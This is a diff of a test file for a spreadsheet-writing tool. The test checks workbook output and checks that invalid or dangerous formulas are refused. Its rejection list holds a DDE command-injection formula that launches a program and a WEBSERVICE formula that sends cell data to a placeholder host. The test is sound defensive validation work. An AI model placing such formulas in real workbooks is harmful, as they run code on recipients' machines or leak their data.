@@ -226,14 +226,14 @@ code <b>
     { name: "It's", rows: [['Only one row']] },
   ];
   out = await write({ path: 'sales.xlsx', sheets: SHEETS });
-  check('5: a workbook, and that its formulas have no results yet', out.startsWith(`Created ${at('sales.xlsx')} (Excel workbook, `) && out.endsWith('Its formulas have no results until Excel opens the file.'), out);
+  check('5: a workbook, and that its formulas have no results yet', out.startsWith(`Created ${at('sales.xlsx')} (Excel workbook, `) && out.endsWith('\n2 formulas have no result until Excel opens the file and works them out.'), out);
   out = await read('sales.xlsx');
   missing = has(out, 'A2: North | B2: 2026-01-31 | C2: 1,200.50 | D2: ? (=C2/SUM(C$2:C$3))', 'A3: South & "East" | B3: 2026-02-28 13:30 | C3: 900.00', 'A4: =text | C4: TRUE', '"It\'s" A1:A1');
   check('5: numbers, dates, formulas, true and text, each as what it is', !missing.length, { missing, out });
   const sheet = zipOf('sales.xlsx').text('xl/worksheets/sheet1.xml');
   check('5: the head stays in view, columns are as wide as asked or as what they hold', /<pane ySplit="1" topLeftCell="A2"/.test(sheet) && /<col min="4" max="4" width="9"/.test(sheet) && !/<pane/.test(zipOf('sales.xlsx').text('xl/worksheets/sheet2.xml')), sheet.slice(0, 900));
   const bad = {
-    '=SUM(A1': /not closed/, '=SUM(A1;A2)': /parted with commas/, "=cmd|' /C calc'!A0": /another program/, '=WEBSERVICE("https://x.example/"&A1)': /asks the web/, "='[Other.xlsx]S'!A1": /another workbook/, '=LET(x,1,x)': /LET or LAMBDA/, '=A1+': /not a whole formula/,
+    '=SUM(A1': /not closed/, '=SUM(A1;A2)': /parted with commas/, "=cmd|' /C calc'!A0": /another program/, '=WEBSERVICE("https://x.example/"&A1)': /asks the web/, "='[Other.xlsx]S'!A1": /another workbook/, '=LET(x,1,x)': /uses LET, which cannot be written/, '=A1+': /not a whole formula/,
   };
   for (const [f, why] of Object.entries(bad)) {
     out = await write({ path: 'bad.xlsx', sheets: [{ rows: [['x'], [f]] }] });
